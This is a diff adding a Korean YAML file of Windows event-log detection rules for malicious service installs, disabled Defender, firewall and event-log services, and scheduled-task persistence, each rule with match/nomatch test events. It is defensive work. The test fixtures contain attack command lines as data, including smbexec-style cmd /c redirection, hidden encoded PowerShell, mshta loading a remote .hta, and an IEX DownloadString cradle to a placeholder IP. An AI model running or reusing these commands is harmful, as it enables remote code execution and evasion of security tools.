@@ -1,0 +1,468 @@
+# 서비스 설치·변경 / 보안 서비스 중지 / 예약 작업 (System 7045·7036·7040, Security 4697·4698·4702·4699, TaskScheduler)
+area: windows-events
+x-lists:
+  userdir_exe: &userdir_exe '(?i)^("[^"]*|[^" ]*)(\\AppData\\|\\Temp\\|\\Users\\Public\\|\\PerfLogs\\|\\Downloads\\|\\\$Recycle\.Bin\\)'
+  known_user_apps: &known_user_apps ['\AppData\Roaming\Zoom\', '\AppData\Local\Microsoft\', '\AppData\Roaming\Microsoft\Teams\', '\AppData\Local\Kakao\', '\AppData\Roaming\Kakao\']
+  stopped: &stopped ['stopped', '중지됨', '중지']
+  disabled: &disabled ['disabled', '사용 안 함']
+defaults:
+  logsource: {product: windows, service: system}
+  tags: [attack.persistence]
+rules:
+  # ------------------------------------------------------------------ 7045 서비스 설치
+  - key: winevt-svc-install-user-writable-path
+    title: 사용자 폴더·임시 폴더의 프로그램이 서비스로 설치됨
+    description: AppData·Temp·공용 폴더처럼 누구나 쓸 수 있는 위치의 프로그램이 Windows 서비스로 등록됐다. 정상 프로그램은 보통 Program Files 에 설치되므로 악성코드 지속 실행을 의심해야 한다.
+    level: medium
+    tags: [attack.t1543.003, attack.privilege_escalation]
+    falsepositives: [일부 업데이트 프로그램의 임시 서비스]
+    detection:
+      selection:
+        EventID: 7045
+        ImagePath|re: *userdir_exe
+      condition: selection
+    tests:
+      match:
+        - win: {EventID: 7045, Channel: system, Data: {ServiceName: WinUpdSvc, ImagePath: 'C:\Users\Public\Libraries\winupd.exe', ServiceType: user mode service, StartType: auto start, AccountName: LocalSystem}}
+      nomatch:
+        - win: {EventID: 7045, Channel: system, Data: {ServiceName: AhnLab V3 Lite Service, ImagePath: '"C:\Program Files\AhnLab\V3Lite40\V3LSvc.exe"', ServiceType: user mode service, StartType: auto start, AccountName: LocalSystem}}
+
+  - key: winevt-svc-install-cmd-c
+    title: 명령 프롬프트(cmd /c) 명령을 실행하는 서비스 설치
+    description: 서비스 실행 경로에 'cmd /c' 명령이 직접 들어 있다. 원격 실행 공격 도구(smbexec 등)가 명령 한 번 실행하려고 임시 서비스를 만드는 전형적인 모습이다.
+    level: high
+    tags: [attack.t1569.002, attack.t1543.003, attack.execution]
+    detection:
+      selection:
+        EventID: 7045
+        ImagePath|contains: ['cmd /c', 'cmd.exe /c', '%COMSPEC%', 'cmd /q /c', 'cmd.exe /q /c', 'cmd.exe" /c']
+      condition: selection
+    tests:
+      match:
+        - win: {EventID: 7045, Channel: system, Data: {ServiceName: BTOBTO, ImagePath: '%COMSPEC% /Q /c echo whoami ^> \\127.0.0.1\C$\__output 2^>^&1 > %TEMP%\execute.bat', ServiceType: user mode service, StartType: demand start, AccountName: LocalSystem}}
+      nomatch:
+        - win: {EventID: 7045, Channel: system, Data: {ServiceName: ALYac Update Service, ImagePath: '"C:\Program Files\ESTsoft\ALYac\AYCUpdSrv.exe"', ServiceType: user mode service, StartType: auto start, AccountName: LocalSystem}}
+
+  - key: winevt-svc-install-powershell
+    title: PowerShell 명령을 실행하는 서비스 설치
+    description: 서비스 실행 경로에 PowerShell 과 숨김·인코딩·다운로드 옵션이 들어 있다. 공격 프레임워크가 원격 PC 에서 악성 스크립트를 SYSTEM 권한으로 실행할 때 쓰는 방법이다.
+    level: high
+    tags: [attack.t1569.002, attack.t1059.001, attack.execution]
+    detection:
+      selection:
+        EventID: 7045
+        ImagePath|contains: ['powershell', 'pwsh']
+      sel_opts:
+        ImagePath|contains: [' -enc', ' -e ', ' -ec ', 'EncodedCommand', 'FromBase64String', 'IEX', 'DownloadString', '-w hidden', 'windowstyle hidden', ' -nop']
+      condition: selection and sel_opts
+    tests:
+      match:
+        - win: {EventID: 7045, Channel: system, Data: {ServiceName: x7f3a, ImagePath: '%COMSPEC% /b /c start /b /min powershell -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AA==', ServiceType: user mode service, StartType: demand start, AccountName: LocalSystem}}
+      nomatch:
+        - win: {EventID: 7045, Channel: system, Data: {ServiceName: Vendor Agent, ImagePath: '"C:\Program Files\Vendor\agent.exe" -service', ServiceType: user mode service, StartType: auto start, AccountName: LocalSystem}}
+
+  - key: winevt-svc-install-loopback-unc
+    title: 자기 자신의 공유 경로(\\127.0.0.1)를 쓰는 서비스 설치
+    description: 서비스 실행 명령에 \\127.0.0.1 같은 자기 자신의 공유 경로가 들어 있다. 원격 명령 실행 도구가 결과를 공유 폴더로 빼내는 방식이다.
+    level: high
+    tags: [attack.t1569.002, attack.t1021.002, attack.lateral_movement]
+    detection:
+      selection:
+        EventID: 7045
+        ImagePath|contains: ['\\127.0.0.1\', '\\localhost\']
+      condition: selection
+    tests:
+      match:
+        - win: {EventID: 7045, Channel: system, Data: {ServiceName: abcd, ImagePath: 'C:\Windows\system32\cmd.exe /Q /c ipconfig 1> \\127.0.0.1\ADMIN$\__1733270400.12 2>&1', StartType: demand start, AccountName: LocalSystem}}
+      nomatch:
+        - win: {EventID: 7045, Channel: system, Data: {ServiceName: Backup Agent, ImagePath: '"C:\Program Files\Backup\agent.exe" --server \\nas01\backup', StartType: auto start, AccountName: LocalSystem}}
+
+  - key: winevt-svc-install-lolbin
+    title: rundll32·regsvr32·mshta 등 시스템 도구로 실행되는 서비스 설치
+    description: 서비스가 별도 프로그램 없이 Windows 기본 도구(rundll32, mshta 등)를 통해 실행되도록 등록됐다. 악성 DLL·스크립트를 숨겨 실행하는 수법이다.
+    level: high
+    tags: [attack.t1543.003, attack.t1218, attack.defense_evasion]
+    detection:
+      selection:
+        EventID: 7045
+        ImagePath|contains: ['rundll32', 'regsvr32', 'mshta', 'wscript', 'cscript', 'certutil', 'bitsadmin']
+      condition: selection
+    tests:
+      match:
+        - win: {EventID: 7045, Channel: system, Data: {ServiceName: SysHelper, ImagePath: 'rundll32.exe C:\ProgramData\x\helper.dll,Start', StartType: auto start, AccountName: LocalSystem}}
+      nomatch:
+        - win: {EventID: 7045, Channel: system, Data: {ServiceName: Zoom Sharing Service, ImagePath: '"C:\Program Files\Zoom\bin\CptService.exe" -user_path "C:\Users\kim\AppData\Roaming\Zoom"', StartType: auto start, AccountName: LocalSystem}}
+
+  - key: winevt-svc-install-driver-user-path
+    title: 사용자·임시 폴더의 드라이버(.sys) 설치
+    description: 커널 드라이버 파일이 사용자 폴더나 임시 폴더에서 설치됐다. 정상 드라이버는 System32\drivers 에 있으므로 루트킷이나 보안 제품 무력화 드라이버를 의심해야 한다.
+    level: high
+    tags: [attack.t1543.003, attack.t1014, attack.privilege_escalation]
+    detection:
+      selection:
+        EventID: 7045
+        ImagePath|re: *userdir_exe
+        ImagePath|endswith: ['.sys', '.sys"']
+      condition: selection
+    tests:
+      match:
+        - win: {EventID: 7045, Channel: system, Data: {ServiceName: kdrv, ImagePath: 'C:\Users\lee\AppData\Local\Temp\kdrv.sys', ServiceType: kernel mode driver, StartType: demand start, AccountName: ''}}
+      nomatch:
+        - win: {EventID: 7045, Channel: system, Data: {ServiceName: VBoxNetLwf, ImagePath: '\SystemRoot\system32\DRIVERS\VBoxNetLwf.sys', ServiceType: kernel mode driver, StartType: demand start, AccountName: ''}}
+
+  - key: winevt-svc-install-known-vulnerable-driver
+    title: 악용이 알려진 취약 드라이버 설치 (BYOVD)
+    description: 공격자가 백신을 끄거나 커널 권한을 얻을 때 즐겨 가져오는 '취약하지만 정상 서명된' 드라이버가 설치됐다.
+    level: medium
+    tags: [attack.t1068, attack.t1562.001, attack.privilege_escalation]
+    falsepositives: [해당 드라이버를 쓰는 오버클럭·하드웨어 관리 도구 (MSI Afterburner, 기가바이트 도구 등)]
+    detection:
+      selection:
+        EventID: 7045
+        ImagePath|endswith:
+          - '\RTCore64.sys'
+          - '\gdrv.sys'
+          - '\dbutil_2_3.sys'
+          - '\mhyprot2.sys'
+          - '\aswArPot.sys'
+          - '\zam64.sys'
+          - '\kprocesshacker.sys'
+          - '\procexp152.sys'
+          - '\AsrDrv101.sys'
+          - '\WinRing0x64.sys'
+      condition: selection
+    tests:
+      match:
+        - win: {EventID: 7045, Channel: system, Data: {ServiceName: RTCore64, ImagePath: 'C:\ProgramData\RTCore64.sys', ServiceType: kernel mode driver, StartType: demand start}}
+      nomatch:
+        - win: {EventID: 7045, Channel: system, Data: {ServiceName: e1dexpress, ImagePath: '\SystemRoot\System32\drivers\e1d68x64.sys', ServiceType: kernel mode driver, StartType: demand start}}
+
+  - key: winevt-svc-install-mimikatz-driver
+    title: 미미캐츠(mimikatz) 드라이버 설치
+    description: 암호 탈취 도구 미미캐츠의 커널 드라이버(mimidrv)가 서비스로 설치됐다. 보안 보호를 풀고 암호를 빼내려는 명백한 공격이다.
+    level: critical
+    tags: [attack.t1543.003, attack.t1003.001, attack.credential_access]
+    detection:
+      selection:
+        EventID: 7045
+      sel_name:
+        - ImagePath|contains: mimidrv
+        - ServiceName: mimidrv
+      condition: selection and sel_name
+    tests:
+      match:
+        - win: {EventID: 7045, Channel: system, Data: {ServiceName: mimidrv, ImagePath: 'C:\Tools\mimidrv.sys', ServiceType: kernel mode driver, StartType: demand start}}
+      nomatch:
+        - win: {EventID: 7045, Channel: system, Data: {ServiceName: mpsdrv, ImagePath: '\SystemRoot\System32\drivers\mpsdrv.sys', ServiceType: kernel mode driver, StartType: demand start}}
+
+  # ------------------------------------------------------------------ 4697 (보안 로그 서비스 설치)
+  - key: winevt-sec-svc-install-cmd-c
+    title: 명령 프롬프트(cmd /c) 명령을 실행하는 서비스 설치 (보안 로그)
+    description: 보안 로그에 'cmd /c' 명령을 직접 실행하는 서비스 설치가 기록됐다. 원격 실행 공격 도구의 임시 서비스 패턴이다.
+    level: high
+    tags: [attack.t1569.002, attack.t1543.003, attack.execution]
+    logsource: {product: windows, service: security}
+    detection:
+      selection:
+        EventID: 4697
+        ServiceFileName|contains: ['cmd /c', 'cmd.exe /c', '%COMSPEC%', 'cmd /q /c', 'cmd.exe /q /c', 'cmd.exe" /c']
+      condition: selection
+    tests:
+      match:
+        - win: {EventID: 4697, Channel: security, Data: {SubjectUserName: it.admin, ServiceName: BTOBTO, ServiceFileName: '%COMSPEC% /Q /c echo dir ^> \\127.0.0.1\C$\__output', ServiceType: '0x10', ServiceStartType: '3', ServiceAccount: LocalSystem}}
+      nomatch:
+        - win: {EventID: 4697, Channel: security, Data: {SubjectUserName: 'PC01$', ServiceName: ALYac Update Service, ServiceFileName: '"C:\Program Files\ESTsoft\ALYac\AYCUpdSrv.exe"', ServiceType: '0x10', ServiceStartType: '2', ServiceAccount: LocalSystem}}
+
+  - key: winevt-sec-svc-install-powershell
+    title: PowerShell 명령을 실행하는 서비스 설치 (보안 로그)
+    description: 보안 로그에 PowerShell 숨김·인코딩 옵션을 쓰는 서비스 설치가 기록됐다. 원격에서 악성 스크립트를 SYSTEM 권한으로 실행하는 수법이다.
+    level: high
+    tags: [attack.t1569.002, attack.t1059.001, attack.execution]
+    logsource: {product: windows, service: security}
+    detection:
+      selection:
+        EventID: 4697
+        ServiceFileName|contains: ['powershell', 'pwsh']
+      sel_opts:
+        ServiceFileName|contains: [' -enc', ' -e ', ' -ec ', 'EncodedCommand', 'FromBase64String', 'IEX', 'DownloadString', '-w hidden', 'windowstyle hidden', ' -nop']
+      condition: selection and sel_opts
+    tests:
+      match:
+        - win: {EventID: 4697, Channel: security, Data: {SubjectUserName: it.admin, ServiceName: a1b2, ServiceFileName: 'powershell.exe -nop -w hidden -enc SQBFAFgA', ServiceType: '0x10', ServiceStartType: '3'}}
+      nomatch:
+        - win: {EventID: 4697, Channel: security, Data: {SubjectUserName: 'PC01$', ServiceName: Vendor Agent, ServiceFileName: '"C:\Program Files\Vendor\agent.exe"', ServiceType: '0x10', ServiceStartType: '2'}}
+
+  # ------------------------------------------------------------------ 7036 보안 서비스 중지
+  - key: winevt-defender-service-stopped
+    title: Microsoft Defender 백신 서비스 중지
+    description: Windows 기본 백신(Defender) 서비스가 멈췄다. 다른 백신 설치 때문일 수도 있지만, 공격자가 악성코드를 실행하기 전에 백신을 끄는 경우가 많다.
+    level: high
+    tags: [attack.t1562.001, attack.defense_evasion]
+    falsepositives: [V3·알약 등 다른 백신 설치로 Defender 가 자동으로 꺼지는 경우]
+    detection:
+      selection:
+        EventID: 7036
+        param1|contains: ['Defender Antivirus', 'Defender 바이러스 백신', 'Windows Defender Service']
+        param2: *stopped
+      condition: selection
+    tests:
+      match:
+        - win: {EventID: 7036, Channel: system, Data: {param1: Microsoft Defender Antivirus Service, param2: stopped}}
+        - win: {EventID: 7036, Channel: system, Data: {param1: Microsoft Defender 바이러스 백신 서비스, param2: 중지됨}}
+      nomatch:
+        - win: {EventID: 7036, Channel: system, Data: {param1: Microsoft Defender Antivirus Service, param2: running}}
+
+  - key: winevt-firewall-service-stopped
+    title: Windows 방화벽 서비스 중지
+    description: Windows 방화벽 서비스가 멈췄다. 외부 접속을 막던 보호가 사라져 원격 공격과 내부 확산이 쉬워진다.
+    level: high
+    tags: [attack.t1562.004, attack.defense_evasion]
+    detection:
+      selection:
+        EventID: 7036
+        param1|contains: ['Windows Defender Firewall', 'Windows Firewall', 'Windows Defender 방화벽', 'Windows 방화벽']
+        param2: *stopped
+      condition: selection
+    tests:
+      match:
+        - win: {EventID: 7036, Channel: system, Data: {param1: Windows Defender Firewall, param2: stopped}}
+      nomatch:
+        - win: {EventID: 7036, Channel: system, Data: {param1: Print Spooler, param2: stopped}}
+
+  - key: winevt-eventlog-service-stopped
+    title: Windows 이벤트 로그 서비스 중지
+    description: 모든 로그를 기록하는 Windows 이벤트 로그 서비스가 멈췄다. 이후 행동이 기록되지 않도록 하려는 공격자의 흔적 지우기일 수 있다.
+    level: high
+    tags: [attack.t1562.002, attack.defense_evasion]
+    detection:
+      selection:
+        EventID: 7036
+        param1: ['Windows Event Log', 'Windows 이벤트 로그']
+        param2: *stopped
+      condition: selection
+    tests:
+      match:
+        - win: {EventID: 7036, Channel: system, Data: {param1: Windows Event Log, param2: stopped}}
+      nomatch:
+        - win: {EventID: 7036, Channel: system, Data: {param1: Windows Event Log, param2: running}}
+
+  # ------------------------------------------------------------------ 7040 시작 유형 변경
+  - key: winevt-defender-service-start-disabled
+    title: Defender 관련 서비스 시작 유형을 '사용 안 함'으로 변경
+    description: Microsoft Defender 백신·네트워크 검사 서비스가 아예 시작되지 않도록 바뀌었다. 재부팅 후에도 백신이 꺼진 상태로 남게 하려는 행위다.
+    level: high
+    tags: [attack.t1562.001, attack.defense_evasion]
+    detection:
+      selection:
+        EventID: 7040
+        param4: [WinDefend, WdNisSvc, Sense, WdBoot, WdFilter, SecurityHealthService]
+        param3: *disabled
+      condition: selection
+    tests:
+      match:
+        - win: {EventID: 7040, Channel: system, Data: {param1: Microsoft Defender Antivirus Service, param2: auto start, param3: disabled, param4: WinDefend}}
+      nomatch:
+        - win: {EventID: 7040, Channel: system, Data: {param1: Microsoft Defender Antivirus Service, param2: demand start, param3: auto start, param4: WinDefend}}
+
+  - key: winevt-firewall-service-start-disabled
+    title: Windows 방화벽 서비스 시작 유형을 '사용 안 함'으로 변경
+    description: Windows 방화벽 서비스가 다시 켜지지 않도록 설정됐다. 방화벽을 영구히 끄려는 행위다.
+    level: high
+    tags: [attack.t1562.004, attack.defense_evasion]
+    detection:
+      selection:
+        EventID: 7040
+        param4: mpssvc
+        param3: *disabled
+      condition: selection
+    tests:
+      match:
+        - win: {EventID: 7040, Channel: system, Data: {param1: Windows Defender Firewall, param2: auto start, param3: disabled, param4: MpsSvc}}
+      nomatch:
+        - win: {EventID: 7040, Channel: system, Data: {param1: Background Intelligent Transfer Service, param2: auto start, param3: disabled, param4: BITS}}
+
+  - key: winevt-eventlog-service-start-disabled
+    title: 이벤트 로그 서비스 시작 유형을 '사용 안 함'으로 변경
+    description: 재부팅 후 이벤트 로그 서비스가 시작되지 않도록 바뀌었다. 로그 기록을 영구적으로 막으려는 행위다.
+    level: high
+    tags: [attack.t1562.002, attack.defense_evasion]
+    detection:
+      selection:
+        EventID: 7040
+        param4: EventLog
+        param3: *disabled
+      condition: selection
+    tests:
+      match:
+        - win: {EventID: 7040, Channel: system, Data: {param1: Windows Event Log, param2: auto start, param3: disabled, param4: EventLog}}
+      nomatch:
+        - win: {EventID: 7040, Channel: system, Data: {param1: Windows Event Log, param2: demand start, param3: auto start, param4: EventLog}}
+
+  - key: winevt-remote-registry-enabled
+    title: 원격 레지스트리 서비스 시작 허용
+    description: 기본으로 꺼져 있는 원격 레지스트리 서비스가 자동·수동 시작으로 바뀌었다. 공격자가 원격에서 암호 해시를 빼내거나 설정을 바꾸려고 켠다.
+    level: medium
+    tags: [attack.t1112, attack.t1003.002, attack.lateral_movement]
+    falsepositives: [원격 관리 도구 사용]
+    detection:
+      selection:
+        EventID: 7040
+        param4: RemoteRegistry
+        param3: ['auto start', 'demand start', '자동 시작', '수동 시작']
+      condition: selection
+    tests:
+      match:
+        - win: {EventID: 7040, Channel: system, Data: {param1: Remote Registry, param2: disabled, param3: auto start, param4: RemoteRegistry}}
+      nomatch:
+        - win: {EventID: 7040, Channel: system, Data: {param1: Remote Registry, param2: auto start, param3: disabled, param4: RemoteRegistry}}
+
+  # ------------------------------------------------------------------ 4698/4702/4699 예약 작업 (보안 로그)
+  - key: winevt-task-created-encoded-powershell
+    title: 인코딩된 PowerShell 명령을 실행하는 예약 작업 생성
+    description: 새 예약 작업이 내용을 알아보기 어렵게 인코딩한 PowerShell 명령을 실행한다. 악성코드가 재부팅 후에도 계속 실행되도록 숨겨 둔 것일 가능성이 높다.
+    level: high
+    tags: [attack.t1053.005, attack.t1059.001, attack.t1027]
+    logsource: {product: windows, service: security}
+    detection:
+      selection:
+        EventID: 4698
+        TaskContent|contains: ['powershell', 'pwsh']
+      sel_enc:
+        - TaskContent|re: '(?i)[\s>]-(e|ec|en|enc|enco|encodedcommand)\s+[A-Za-z0-9+/=]{16,}'
+        - TaskContent|contains: 'FromBase64String'
+      condition: selection and sel_enc
+    tests:
+      match:
+        - win: {EventID: 4698, Channel: security, Data: {SubjectUserName: lee.acct, TaskName: '\OneDriveSync', TaskContent: '<Task><Actions Context="Author"><Exec><Command>powershell.exe</Command><Arguments>-nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA</Arguments></Exec></Actions></Task>'}}
+      nomatch:
+        - win: {EventID: 4698, Channel: security, Data: {SubjectUserName: it.admin, TaskName: '\IT\Cleanup', TaskContent: '<Task><Actions Context="Author"><Exec><Command>powershell.exe</Command><Arguments>-ExecutionPolicy Bypass -File C:\Scripts\cleanup.ps1</Arguments></Exec></Actions></Task>'}}
+
+  - key: winevt-task-created-user-writable-path
+    title: 임시·공용 폴더의 프로그램을 실행하는 예약 작업 생성
+    description: 새 예약 작업이 Temp·AppData\Roaming·공용 폴더에 있는 프로그램을 실행한다. 악성코드가 자신을 주기적으로 다시 실행하게 만드는 흔한 방법이다.
+    level: medium
+    tags: [attack.t1053.005]
+    logsource: {product: windows, service: security}
+    falsepositives: [사용자 폴더에 설치되는 일부 프로그램의 업데이트 작업]
+    detection:
+      selection:
+        EventID: 4698
+        TaskContent|re: '(?i)<Command>[^<]*(\\AppData\\Roaming\\|\\AppData\\Local\\Temp\\|\\Windows\\Temp\\|\\Users\\Public\\|\\PerfLogs\\|\\Downloads\\|%TEMP%|%APPDATA%|%PUBLIC%)'
+      filter_known:
+        TaskContent|contains: *known_user_apps
+      condition: selection and not filter_known
+    tests:
+      match:
+        - win: {EventID: 4698, Channel: security, Data: {SubjectUserName: lee.acct, TaskName: '\Updater', TaskContent: '<Task><Actions Context="Author"><Exec><Command>C:\Users\lee.acct\AppData\Roaming\upd\svchost.exe</Command></Exec></Actions></Task>'}}
+      nomatch:
+        - win: {EventID: 4698, Channel: security, Data: {SubjectUserName: lee.acct, TaskName: '\OneDrive Standalone Update Task', TaskContent: '<Task><Actions Context="Author"><Exec><Command>%localappdata%\Microsoft\OneDrive\OneDriveStandaloneUpdater.exe</Command><Arguments>/reporting</Arguments></Exec></Actions></Task>'}}
+
+  - key: winevt-task-created-remote-script-args
+    title: 인터넷 주소나 스크립트를 인자로 받는 예약 작업 생성 (mshta·rundll32 등)
+    description: 새 예약 작업의 실행 인자에 인터넷 주소(http)나 javascript 스킴이 들어 있다. 실행할 때마다 원격에서 악성 스크립트를 받아 돌리는 방식이다.
+    level: high
+    tags: [attack.t1053.005, attack.t1218, attack.t1105]
+    logsource: {product: windows, service: security}
+    detection:
+      selection:
+        EventID: 4698
+        TaskContent|re: '(?i)<Arguments>[^<]*(https?://|javascript:|vbscript:)'
+      condition: selection
+    tests:
+      match:
+        - win: {EventID: 4698, Channel: security, Data: {SubjectUserName: lee.acct, TaskName: '\Sync', TaskContent: '<Task xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task"><Actions><Exec><Command>mshta.exe</Command><Arguments>http://198.51.100.3/a.hta</Arguments></Exec></Actions></Task>'}}
+      nomatch:
+        - win: {EventID: 4698, Channel: security, Data: {SubjectUserName: 'PC01$', TaskName: '\MicrosoftEdgeUpdateTaskMachineUA', TaskContent: '<Task xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task"><Actions><Exec><Command>C:\Program Files (x86)\Microsoft\EdgeUpdate\MicrosoftEdgeUpdate.exe</Command><Arguments>/ua /installsource scheduler</Arguments></Exec></Actions></Task>'}}
+
+  - key: winevt-task-created-download-cradle
+    title: 파일 다운로드 명령을 실행하는 예약 작업 생성
+    description: 새 예약 작업이 PowerShell·curl·certutil 등으로 인터넷에서 파일을 받아 오는 명령을 실행한다. 악성코드가 주기적으로 추가 악성 파일을 받아 오는 방식이다.
+    level: high
+    tags: [attack.t1053.005, attack.t1105, attack.command_and_control]
+    logsource: {product: windows, service: security}
+    detection:
+      selection:
+        EventID: 4698
+        TaskContent|re: '(?i)<Arguments>[^<]*(DownloadString|DownloadFile|DownloadData|Invoke-WebRequest|\biwr\s|Net\.WebClient|Start-BitsTransfer|urlcache|\bcurl(\.exe)?\s|\bwget\s)'
+      condition: selection
+    tests:
+      match:
+        - win: {EventID: 4698, Channel: security, Data: {SubjectUserName: lee.acct, TaskName: '\Telemetry', TaskContent: '<Task><Actions><Exec><Command>powershell.exe</Command><Arguments>-c IEX (New-Object Net.WebClient).DownloadString(''http://198.51.100.3/p'')</Arguments></Exec></Actions></Task>'}}
+      nomatch:
+        - win: {EventID: 4698, Channel: security, Data: {SubjectUserName: it.admin, TaskName: '\IT\Backup', TaskContent: '<Task><Actions><Exec><Command>C:\Windows\System32\robocopy.exe</Command><Arguments>D:\Data \\nas01\backup /MIR</Arguments></Exec></Actions></Task>'}}
+
+  - key: winevt-task-updated-encoded-powershell
+    title: 기존 예약 작업이 인코딩된 PowerShell 명령으로 변경됨
+    description: 이미 있던 예약 작업의 실행 명령이 인코딩된 PowerShell 로 바뀌었다. 정상 작업을 몰래 고쳐 악성코드를 숨기는 수법이다.
+    level: high
+    tags: [attack.t1053.005, attack.t1059.001, attack.t1027]
+    logsource: {product: windows, service: security}
+    detection:
+      selection:
+        EventID: 4702
+        TaskContentNew|contains: ['powershell', 'pwsh']
+      sel_enc:
+        - TaskContentNew|re: '(?i)[\s>]-(e|ec|en|enc|enco|encodedcommand)\s+[A-Za-z0-9+/=]{16,}'
+        - TaskContentNew|contains: 'FromBase64String'
+      condition: selection and sel_enc
+    tests:
+      match:
+        - win: {EventID: 4702, Channel: security, Data: {SubjectUserName: lee.acct, TaskName: '\Microsoft\Windows\Maintenance\WinSAT', TaskContentNew: '<Task><Actions><Exec><Command>powershell</Command><Arguments>-ec SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA</Arguments></Exec></Actions></Task>'}}
+      nomatch:
+        - win: {EventID: 4702, Channel: security, Data: {SubjectUserName: 'PC01$', TaskName: '\Microsoft\Windows\Maintenance\WinSAT', TaskContentNew: '<Task><Actions><Exec><Command>%windir%\system32\WinSAT.exe</Command><Arguments>formal</Arguments></Exec></Actions></Task>'}}
+
+  - key: winevt-defender-task-deleted
+    title: Microsoft Defender 예약 작업 삭제
+    description: Defender 정기 검사·정리용 예약 작업이 삭제됐다. 공격자가 백신 검사가 돌지 않도록 하려는 행위일 수 있다.
+    level: medium
+    tags: [attack.t1562.001, attack.defense_evasion]
+    logsource: {product: windows, service: security}
+    detection:
+      selection:
+        EventID: 4699
+        TaskName|contains: '\Microsoft\Windows\Windows Defender\'
+      condition: selection
+    tests:
+      match:
+        - win: {EventID: 4699, Channel: security, Data: {SubjectUserName: lee.acct, TaskName: '\Microsoft\Windows\Windows Defender\Windows Defender Scheduled Scan'}}
+      nomatch:
+        - win: {EventID: 4699, Channel: security, Data: {SubjectUserName: 'PC01$', TaskName: '\GoogleSystem\GoogleUpdater\GoogleUpdaterTaskSystem131'}}
+
+  # ------------------------------------------------------------------ 작업 스케줄러 운영 로그
+  - key: winevt-tasksched-action-user-writable-path
+    title: 임시·공용 폴더의 프로그램이 예약 작업으로 실행됨
+    description: 작업 스케줄러가 Temp·AppData\Roaming·공용 폴더의 프로그램을 실행했다. 악성코드가 예약 작업으로 자신을 되살리는 전형적인 모습이다.
+    level: medium
+    tags: [attack.t1053.005, attack.execution]
+    logsource: {product: windows, service: taskscheduler}
+    falsepositives: [사용자 폴더에 설치되는 일부 프로그램]
+    detection:
+      selection:
+        EventID: [200, 201]
+        ActionName|contains: ['\AppData\Roaming\', '\AppData\Local\Temp\', '\Windows\Temp\', '\Users\Public\', '\PerfLogs\', '\Downloads\']
+      filter_known:
+        ActionName|contains: *known_user_apps
+      condition: selection and not filter_known
+    tests:
+      match:
+        - win: {EventID: 200, Channel: taskscheduler, Data: {TaskName: '\Updater', ActionName: 'C:\Users\lee\AppData\Roaming\upd\svchost.exe', TaskInstanceId: '{11111111-2222-3333-4444-555555555555}'}}
+      nomatch:
+        - win: {EventID: 200, Channel: taskscheduler, Data: {TaskName: '\MicrosoftEdgeUpdateTaskMachineUA', ActionName: 'C:\Program Files (x86)\Microsoft\EdgeUpdate\MicrosoftEdgeUpdate.exe', TaskInstanceId: '{11111111-2222-3333-4444-555555555556}'}}
+
+  - key: winevt-tasksched-action-script-host
+    title: mshta·wscript·regsvr32 가 예약 작업으로 실행됨
+    description: 작업 스케줄러가 스크립트 실행 도구(mshta, wscript, cscript, regsvr32)를 실행했다. 파일 없는 악성코드가 예약 작업으로 스크립트를 돌릴 때 흔하다.
+    level: medium
+    tags: [attack.t1053.005, attack.t1218, attack.execution]
+    logsource: {product: windows, service: taskscheduler}
+    falsepositives: [오래된 VBScript 기반 관리 스크립트]
+    detection:
+      selection:
+        EventID: [200, 201]
+        ActionName|endswith: ['\mshta.exe', '\wscript.exe', '\cscript.exe', '\regsvr32.exe']
+      condition: selection
+    tests:
+      match:
+        - win: {EventID: 200, Channel: taskscheduler, Data: {TaskName: '\Sync', ActionName: 'C:\Windows\System32\mshta.exe', TaskInstanceId: '{11111111-2222-3333-4444-555555555557}'}}
+      nomatch:
+        - win: {EventID: 200, Channel: taskscheduler, Data: {TaskName: '\Microsoft\Windows\Defrag\ScheduledDefrag', ActionName: 'C:\Windows\System32\defrag.exe', TaskInstanceId: '{11111111-2222-3333-4444-555555555558}'}}
